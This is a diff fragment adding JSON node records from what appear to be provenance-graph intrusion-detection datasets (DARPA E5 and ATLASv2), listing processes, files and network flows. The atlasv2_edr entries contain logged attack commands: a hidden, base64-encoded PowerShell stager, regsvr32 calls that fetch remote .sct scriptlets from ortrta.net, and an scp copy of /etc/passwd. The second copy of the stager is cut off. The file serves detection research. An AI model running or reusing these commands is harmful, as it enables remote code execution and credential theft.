+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None de.belu.appstarter"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/dev/ashmem"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None /system/bin/toybox"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/org.mozilla.fennec_vagrant/files/mozilla/profiles.ini"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/local/tmp"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/com.android.providers.contacts/databases/calllog.db"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/data/data/com.android.providers.media/databases/external.db"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "file",
+        "label": "/dev/__properties__/u:object_r:system_prop:s0"
+      },
+      {
+        "dataset": "E5-CLEARSCOPE",
+        "node_type": "subject",
+        "label": "None /data/local/tmp/tester"
+      }
+    ],
+    "E5-FIVEDIRECTIONS": [
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None None"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\AppData\\\\\\\\Local\\\\\\\\Temp\\\\\\\\ctfhost2.exe.Manifest\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\AppData\\\\\\\\Local\\\\\\\\Temp\\\\\\\\ctfhost2.exe.Local\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\WINDOWS\\\\\\\\system32\\\\\\\\ctfhost2.exe\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\Desktop\\\\\\\\20190502_elevate2_windows_Release\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\screenshot.png\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None c:\\\\windows\\\\system32\\\\svchost.exe -k netsvcs -p -s BITS"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Program Files\\\\\\\\mozilla\\\\\\\\firefox\\\\\\\\browser\\\\\\\\features\\\\\\\\screenshots@mozilla.org.xpi\\\\\\\\install.rdf\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Program Files\\\\\\\\mozilla\\\\\\\\firefox\\\\\\\\browser\\\\\\\\features\\\\\\\\screenshots@mozilla.org.xpi\\\\\\\\manifest.json\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Users\\\\\\\\admin\\\\\\\\20190503_sysmon_win10\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\Program Files\\\\\\\\mozilla\\\\\\\\firefox\\\\\\\\browser\\\\\\\\features\\\\\\\\screenshots@mozilla.org.xpi\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\WINDOWS\\\\\\\\System32\\\\\\\\DriverStore\\\\\\\\FileRepository\\\\\\\\sysmon.inf_amd64_4e94e0f31be37f70\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{\"\\\\\\\\Device\\\\\\\\HarddiskVolume2\\\\\\\\WINDOWS\\\\\\\\System32\\\\\\\\DriverStore\\\\\\\\FileRepository\\\\\\\\sysmon.inf_amd64_4e94e0f31be37f70\\\\\\\\sysmon.inf\"}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "file",
+        "label": "{NULL}"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49994->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49995->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49996->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49997->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "subject",
+        "label": "None \\\"C:\\\\Users\\\\admin\\\\AppData\\\\Local\\\\Temp\\\\ctfhost2.exe\\\""
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49998->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:49999->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:50000->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:50001->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:50002->215.237.119.171:80"
+      },
+      {
+        "dataset": "E5-FIVEDIRECTIONS",
+        "node_type": "netflow",
+        "label": "128.55.12.56:50003->215.237.119.171:80"
+      }
+    ],
+    "E5-THEIA": [
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd /usr/sbin/sshd -D"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd sshd: [accepted]    "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd sshd: admin [priv]  "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd sshd: admin@pts/3   "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/local/lib/firefox-54.0.1/firefox firefox"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:22->128.55.12.167:58983"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "file",
+        "label": "/var/log/sshdlog"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:22->128.55.12.167:58984"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "file",
+        "label": "/run/shm/lc"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:22->128.55.12.167:58985"
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "/usr/sbin/sshd sshd: admin@notty   "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "subject",
+        "label": "swapper/0 "
+      },
+      {
+        "dataset": "E5-THEIA",
+        "node_type": "netflow",
+        "label": "128.55.12.110:40837->208.203.20.42:80"
+      }
+    ],
+    "E5-TRACE": [
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/scp scp -r /etc/passwd admin@128.55.12.110:./test/"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/ssh /usr/local/bin/ssh -x -oForwardAgent=no -oPermitLocalCommand=no -oClearAllForwardings=yes -l admin -- 128.55.12.110 scp -r -t ./test/"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/firefox firefox"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "//sshd /usr/sbin/sshd -D"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "netflow",
+        "label": "128.55.12.118:52012->35.106.122.76:80"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "netflow",
+        "label": "128.55.12.118:39746->69.155.209.87:80"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/usr/local/firefox-54.0.1/build/win32/crashinjectdll"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/du du -sh /bin /boot /data /dev /etc /home /initrd.img /lib /lib64 /lost+found /media /mnt /opt /proc /root /run /sbin /srv /sys /tmp /usr /var /vmlinuz"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/dev/null"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test/My Pictures"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/etc/ld.so.cache"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test/My Pictures/Camera Roll"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test/My Pictures/Saved Pictures"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test/My Videos"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/home/admin/test/My Music"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/dev/urandom"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/usr/local/firefox-54.0.1/toolkit/crashreporter/injector"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/du du -sh /bin /boot /data /dev /dropper /etc /home /initrd.img /lib /lib64 /lost+found /media /mnt /opt /proc /root /run /sbin /srv /sys /tmp /usr /var /vmlinuz"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "//sshd /usr/sbin/sshd -D -R"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/bash bash -c scp -r -t ./test/"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "subject",
+        "label": "/home/admin/scp scp -r -t ./test/"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/usr/src/linux-headers-4.4.0-31/zfs/cmd/zinject"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/proc"
+      },
+      {
+        "dataset": "E5-TRACE",
+        "node_type": "file",
+        "label": "/usr/src/linux-headers-4.4.0-31/tools/testing/fault-injection"
+      }
+    ],
+    "atlasv2_edr": [
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\program files\\mozilla firefox\\plugin-container.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\program files\\microsoft office\\office14\\winword.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\cmd.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\program files\\microsoft office\\office14\\excel.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\mshta.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAnAHAAbwB3AGUAcgBzAGgAZQBsAGwALgBlAHgAZQAnAH0AZQBsAHMAZQB7ACQAYgA9ACQAZQBuAHYAOgB3AGkAbgBkAGkAcgArACcAXABzAHkAcwB3AG8AdwA2ADQAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACcAfQA7ACQAcwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEQAaQBhAGcAbgBvAHMAdABpAGMAcwAuAFAAcgBvAGMAZQBzAHMAUwB0AGEAcgB0AEkAbgBmAG8AOwAkAHMALgBGAGkAbABlAE4AYQBtAGUAPQAkAGIAOwAkAHMALgBBAHIAZwB1AG0AZQBuAHQAcwA9ACcALQBuAG8AcAAgAC0AdwAgAGgAaQBkAGQAZQBuACAALQBjACAAJgAoAFsAcwBjAHIAaQBwAHQAYgBsAG8AYwBrAF0AOgA6AGMAcgBlAGEAdABlACgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBJAE8ALgBTAHQAcgBlAGEAbQBSAGUAYQBkAGUAcgAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEkATwAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgAuAEcAegBpAHAAUwB0AHIAZQBhAG0AKAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBtACgALABbAFMAeQBzAHQAZQBtAC4AQwBvAG4AdgBlAHIAdABdADoAOgBGAHIAbwBtAEIAYQBzAGUANgA0AFMAdAByAGkAbgBnACgAKAAoACcAJwBIADQAcwBJAEEARwBUADYAMQBtAEkAQwBBADcAVgBXAGIAVwAvAGEAUwBCAEQAKwBYAHEAbgAvAHcAYQBxAFEATQBDAHIAQgBOAGkARQBSAFIASwBwADAAewAwAH0AcgB5AG0AcwBYAG0AewAwAH0AcwBRAE0AVQBuAFQAYgAyAFkAagBhAHMAdgBjAFIAZQBRADAAaQB2AC8ALwAxAG0AQQBUAGUAcABrAHQAJwAnACsAJwAnADcAMQBUAHEAbwBsAHkAKwB2ACcAJwArACcAJwBkAG0AZABuAFoAWgA1ADYAWgAyAFcAVQBXACsANQB5AHcAVwBBAG8AZQBPAHQAZgBTADEALwBmAHYAcABOAE0AegBSAEEAbQBLAEoATABsAEEAawB5AEEATgB5AGwASgBoAGIAWABSAEsAegA2AHUARgBWAFYAWAA2AEoATQBsAHoAZgBiAE4AcABzAFEAaQBSAGUASABGADEAWgBXAFIASgBnAG0ATgArAC8ASwA5ADAATQBkAGYAVABGAEUAZAAzAGwATwBCAFUATABrAGwALwBTAGQANABLAEoALwBoAHMAYwBIAGUAUABmAFMANQA5AGwAUQBwAC8AVgByAHEAVQAzAFMARgA2AEUAdABzAGIAeQBGADkAaAA2AFUAeQBQACcAJwArACcAJwBBADcARgAyAHcAMwB3AGsASABLAHYAWQBHADAAcQA0AFgAUAB6AHkAcABWAGkAYQBuADIAbQBMAFMAdgBzAGgAUQB6AFMAVgBpAC8AWQArADUAVABpAHEAQgBKAFEAVwBTADkASwAzAGsAdABqAFEAMgBXACsAdwBYAEQAUwBKAG4ANwBDAFUATABYAG4ARgBJAC8ARgA1AHQAVABLAEoAVQA3AFQARQBGAGwAagBiAFkAaABQAHoARgBRAHYAUwBJAGgAegBsACsAVABBAEoANQBsAGsAUwBpAHoATQBKAEkAMABjAFIAdQBRAGoARABZAGMASgA4AFAAUQBnAFMAbgBLAGIARgBzAGoAUQBYADUAdQBlAEwAewAwAH0AUgAvAHkALwBMAFQAMwBPAEkAcwA1AGkAWABDAGwASAAzACcAJwArACcAJwBPAGMAcwBJADIATgBrAHkAMwB7ADAAfQBjAFYAcgBwAG8AVABpAGcAZQBJAHkAWABDADkAQwB5AGUAVQBMAGkAYwBGAEUAcQBnAGQAaQBXAHIAYgBGAGMAaQBEAE4ASwB5ADkASgAvAE0AUwBOAGIAZQBKAGMAagA5ADYAdABLADgAawBzAGwAawBCAHIAeQBwAEYAUwBHAGcATAA0ADYAcABjAG0AQwBqAE8ASwBqAFgAdgBFAE4ATgA0ADgAVQBLAE0ARgB6AG8AZwBHAEEAOQAwADMAZwB0ADgAeQA1AHcAJwAnACsAJwAnADgAZwBnAGYAWQBNADcAegB7ADAAfQBQADUATQB6ACsAcwBZAFAAQgBZAEgAcgBLAFUASABKAFEALwBTAFcAcABaAE0AbQBGADMAewAwAH0ARgBtAHkAaAA5ACsAQwBrADIAUwA0AHQAUABpAE8AdAAxAFQAWQB0AHMAcQAvAGEAawB2AEwARgBVAEUAdABHAHMARABFADMARwBVAGsAVwBEAHkAcgAvAHsAMAB9AEQANQBBAHIANgBJAGgATQB6AFAAYQBkAHoAQwBTAHsAMAB9AEwAagAxAGoANQBHAEUAZgBGAHoAcABzAHAAdgB7ADAAfQBRAE0AdgBLAFQANwBBAFUAYwBuAEYATABIAEIAUABMAHAANABXAGMATgBEAEMARgBJAGUASQBDADQAdwBGAEwAVgA2AHAAdABTAFAAQwB2ACsAcwAyAE0AMABJAEQAbgBPAGcAKwB7ADAAfQBEAFEARgByAHkARABjAHAAUgArAGQATwBZAFoATgBMAHYAWgBqAEUAMABlAEEAMwBQAEUAZgBlAEYAcABZAFEAbgA3AGcAWABQAHEAVQBFAC8AdAA4AGQALwBFAFAAUQBrAFcARABvAGoAUQB0AFMAOABNAE0ARQB0AFEAdgBTAHoAWgBHAEYARQBPAGUANgAzAEYASwBUAGsAdAA2AHsAMAB9AHQAbABoAFcASAB7ADAAfQAyADEAOAB3AG8ASgB6ADUASwBlAFcANQB1AFUAZgBvAFIAegBkAE8AdQBCAG8AdABUAG4AbQBRACsAaABCAFEAUQBjAE8AdwBOADkAZwBtAGkAQQBwAEMAeQAxAEMATQBCACcAJwArACcAJwBiAHUANQB0AEUAdQBhADcARgA5ACsARQB3ADAAQwBVAFEAdQBLAEEAcABTADIARQBBADIAWQBFAEQARABZAFgAUgBFAGwARQBRAGQAJwAnACsAJwAnAHEAMgBTAGgAVQBiADgAMwA2ADAAbwBUAGcAQwBpAFUATwAxADYARgBBAFUAUQBtADAANABKAGMAZQBCAFYAeQBqAEUAUQBmAEYAdABMAC8ATQBrAE8ARABKAGUAbwBKAEwARAA4AGMASgBIAEMATABWAE4ARwBTADkATABMAGsAawA0AGwAQgA2AEIAYwBEAFQANABIAHcANgA4AEwAagBqAEMARQB5AFAAQgBwADYAagBJAGUAVgA3AE4AbQAzAHMAdQBpAEYAOQBJAC8AZAAyAFQAbwBPAGMASgBuAEEATQBVAEMAUQBjAFkATwBnAG0ATABtAGkAagBGAGwANwBWAGoAZABaAEUALwBLAEEAJwAnACsAJwAnAE0AeQAxAE8ARwBaAHQAbgBvADIAdwBlADYAYQBhAFAAMABkAHYAQwBhADgARQAzAEwAZQBaACsAYQB5AFAAdQBRAHEAaQAwAHoAZgBTAEkAZgBkAFQAbAAwAG4AdQAzAEQAbgAxAHkAMwBkAEQANgA0AEQAMwBMAEQAZABHAHIAZgAnACcAKwAnACcAYgBmAFcANAAnACcAKwAnACcATQA5AGQANgBJAHEATQAzAGEAeQBtACsAJwAnACsAJwAnAHEAagBoAGgAcgBZAFQAagBSAGUAdwA1AFIAdwArAG4ASwBwACsAcQB3ADEAVgBQAHMAYQBhAHEAUwBYAGMAOABUAHQAbwA0ADIALwBGAHEAdABkADYAdgBxADUAKwBlADEAdwBiAG0ANgBCAHUAJwAnACsAJwAnAGkAbQBvAEwAZgBXAEEAeQBzAGkAdQA4AGMAYgBHAEUATQBaAEgAZAB3ADAAKwAyAGwAVAA3AGQAUAAyAHQAVABHACsAOAA2AHEAZABtAFUAZAA3AFMAcQAyAHoAVwBuAG8AcwB0AFMAKwBuAEwAVQBWAFIARwBnAEgAcQBYAHQAQgBBAGIANwBLAGcAUwBqAFAAawBqAHAAbgBUADgANgBPAG0AbwByAGgAbQB3AEoAMgBKAFoAagBtAFQAagB5AHQAYgBuAE4AUAB7ADAAfQBHAHAAZgBJAGUAMAB5AG4AZABsADIANwB1AGQAZgBEAHoAMgAxAHQATgBRACcAJwArACcAJwBXAGQAbwBOAHQANABRAHEAMAAwAHQATAAwAEwAZABlAGIAdABRAHMAZgByADMAUABmAGIARABhAGYAZgBDAFUAUABUADYAVwBmAG0AZgBSAHIANgA4AGYAUgB5ADQAUABpAFoAYQBhAHoARABjAGQAVwA5AFIAOQBYADYAMQByAHoAWABIADgAMgBXAGUATgB2AGgATwBLAEwANwBtAFQAZgBiAFkAcQBOACsAWQBlADEAcgBPADcAMABiAFgAcgBwAHsAMAB9AEYAQwBzAE4AMQA1AGwAVQBXAFEAdgA4AFkAQgAvADMANABNAFMAQQBhAE0ASwBYAEcAOAAwADEAUgB7ADAAfQBPAFQAegA3AHAAVABiAFYASQBOADIAbwA3AFcAcwBHADYAZgA2AEgANQBVAHIAZQAvAHUASgBtADEAdQByAFMAOABNAC8ANgBtADkAcwA5AHsAMAB9AFEATgBaADgAcwAxAHsAMAB9AG8AMQBSADYAaQBEAHIAKwBQADYAbgBhACcAJwArACcAJwBKAE4ANAArADYAawBHAHUAcABtAFIAdAByAGkAZgBLADUAbQBlACcAJwArACcAJwBXAGoAQQAzAFoAdgA3AHIAYQBMAE4AWgBnADgARwBiAGIAQwB3AFoAZQBwADYAUAB3ADUAUgBPAEIANgBoAFYAYwBOAEQAUABiAGMAYgBNADkAQgAxAEwAWQBHAEoAaAB3AHkAMQAyACsAJwAnACsAJwAnADIAQgAvAFAAUgBXAEQAOABaAGoAUgBwAG8AZwAzADEAMgAxADYANgAzAGIARQBIAHcAZQBCAHYANAA1AEcAKwAvAEEAMABlADUARwBSADcAbwArADAAZwBGAGYAZQBIAFcAOQBZAHoASAB2ADgAOQBpADUAVwBDAHIAdQAnACcAKwAnACcARwB2AFkAbQBPAEwAaQBGADkAUgBEAFcASABEAGMASwBnAGYAVQB7ADAAfQBVAFIAcABlAFoAOQBkAHoAaABtAFQAbgBOADMAYwAxAHMASQAvAGQANgBVADUAVABHAEkASgBvAEsAJwAnACsAJwAnAGQAWABHAFAAdQBoAGQAcQAxAFAANwBJAHAAdgAnACcAKwAnACcAZABqAHYAUgBNAE0AVABSAEcAWgB3ADkANgBaADYAaABvAG8AMAArAGYAUABnAEMAaAA1AHsAMAB9AE0AUwA4AC8AUABxAG8AcwBDAHMAdQBpAGoAMQA3ADkAOABWAE4AdQA0AEwAVAB2ACsAcwBqAFoAawBvAFMAVgBlAEkAQQB0AGUAaABRACsAWABGAHAAcwBPAFMAegBxAG4AbgBEAEIAawBSAEcAcgBKADgAdQBMAGUAcwBjAFIASgBqAEMAcgAwAGUAYgBnAE4ANQBuAHUAcQBVAE0AbAA5ADAAdgBFAE4AMwBnAG0ANQA3ADcASQBHAGkASgBVAC8ANgBCADUALwBlAEcAcABXAGsANwA0AEsAbAA1ADEANgBZAFQAMQAxAGQAegBjAEIATAB5AEgAMgBSAG0AWgBVAGIASABJAGQAOABWAFYAWQBmAHoAMQBVAFYAZQBwAGoANgBxAE4AWQBPAGEAZgA3AHIAWgB6AFAAWQBaAGkAOABmAGoASgBWAEYARgB3AFIAbwBjAHQAdgAwAFkAQgB2AE0AawBhACcAJwArACcAJwBVAGsAeQA3ADgAZgBMAGIAagBxAGMAQwBpADgAUAA4AGYAcgBaADkARABCADMAbQBzAG8AbABWAEMANABqAHoAVgBNAEEATgBoAGsAagBMADYARQA3ADMAQwB1ADcAMAB7ADAAfQA0AGkAUgAyAEEAcABzAEgAQgA1ACsASwBTAEkAeQBnAEMANgBtAGYANABRAFMAcAB3AGMAUQBWADQAZQBhAFUAbwA0AEcAMwA3ADkAOQBMAG0AVgBJAGgAWAA4AEEAbgArAGoAVABiAFAAYwAvACsAdwArAGsAdABVAFUAcwBzAEMAbgBGAGUAVABQADAANgA4ADYARgA2AC8ARQBRAEEAUABFAFEANgBTAE4AdgBRAFQAaQBvACsAWABtADcAZAB7ADAAfQBPAEcAWABLAGkALwBoAEMAYwBDAEEATgBsAHEAZABIAFgAUABZAEgAJwAnACsAJwAnAEcAVAArAHoANABBAEoANQBhAEcAbAAvAEEAMgBTAGUASwBZAEIAbABEAEEAQQBBACcAJwApAC0AZgAnACcAeAAnACcAKQApACkAKQAsAFsAUwB5AHMAdABlAG0ALgBJAE8ALgBDAG8AbQBwAHIAZQBzAHMAaQBvAG4ALgBDAG8AbQBwAHIAZQBzAHMAaQBvAG4ATQBvAGQAZQBdADoAOgBEAGUAYwBvAG0AcAByAGUAcwBzACkAKQApAC4AUgBlAGEAZABUAG8ARQBuAGQAKAApACkAKQAnADsAJABzAC4AVQBzAGUAUwBoAGUAbABsAEUAeABlAGMAdQB0AGUAPQAkAGYAYQBsAHMAZQA7ACQAcwAuAFIAZQBkAGkAcgBlAGMAdABTAHQAYQBuAGQAYQByAGQATwB1AHQAcAB1AHQAPQAkAHQAcgB1AGUAOwAkAHMALgBXAGkAbgBkAG8AdwBTAHQAeQBsAGUAPQAnAEgAaQBkAGQAZQBuACcAOwAkAHMALgBDAHIAZQBhAHQAZQBOAG8AVwBpAG4AZABvAHcAPQAkAHQAcgB1AGUAOwAkAHAAPQBbAFMAeQBzAHQAZQBtAC4ARABpAGEAZwBuAG8AcwB0AGkAYwBzAC4AUAByAG8AYwBlAHMAcwBdADoAOgBTAHQAYQByAHQAKAAkAHMAKQA7AA=="
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\mshta.exe C:\\Windows\\System32\\mshta.exe -Embedding"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\regsvr32.exe regsvr32 /s /n /u /i:http://ortrta.net:8080/fygPgMir5J.sct scrobj.dll"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\program files\\microsoft office\\office14\\winword.exe \"C:\\Program Files\\Microsoft Office\\Office14\\WINWORD.EXE\" "
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\regsvr32.exe None"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\regsvr32.exe regsvr32 /s /n /u /i:http://ortrta.net:8080/sF5riGj4K26DK.sct scrobj.dll"
+      },
+      {
+        "dataset": "atlasv2_edr",
+        "node_type": "subject",
+        "label": "c:\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAnAHAAbwB3AGUAcgBzAGgAZQBsAGwALgBlAHgAZQAnAH0AZQBsAHMAZQB7ACQAYgA9ACQAZQBuAHYAOgB3AGkAbgBkAGkAcgArACcAXABzAHkAcwB3AG8AdwA2ADQAXABXAGkAbgBkAG8AdwBzAFAAbwB3AGUAcgBTAGgAZQBsAGwAXAB2ADEALgAwAFwAcABvAHcAZQByAHMAaABlAGwAbAAuAGUAeABlACcAfQA7ACQAcwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEQAaQBhAGcAbgBvAHMAdABpAGMAcwAuAFAAcgBvAGMAZQBzAHMAUwB0AGEAcgB0AEkAbgBmAG8AOwAkAHMALgBGAGkAbABlAE4AYQBtAGUAPQAkAGIAOwAkAHMALgBBAHIAZwB1AG0AZQBuAHQAcwA9ACcALQBuAG8AcAAgAC0AdwAgAGgAaQBkAGQAZQBuACAALQBjACAAJgAoAFsAcwBjAHIAaQBwAHQAYgBsAG8AYwBrAF0AOgA6AGMAcgBlAGEAdABlACgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBJAE8ALgBTAHQAcgBlAGEAbQBSAGUAYQBkAGUAcgAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEkATwAuAEMAbwBtAHAAcgBlAHMAcwBpAG8AbgAuAEcAegBpAHAAUwB0AHIAZQBhAG0AKAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEkATwAuAE0AZ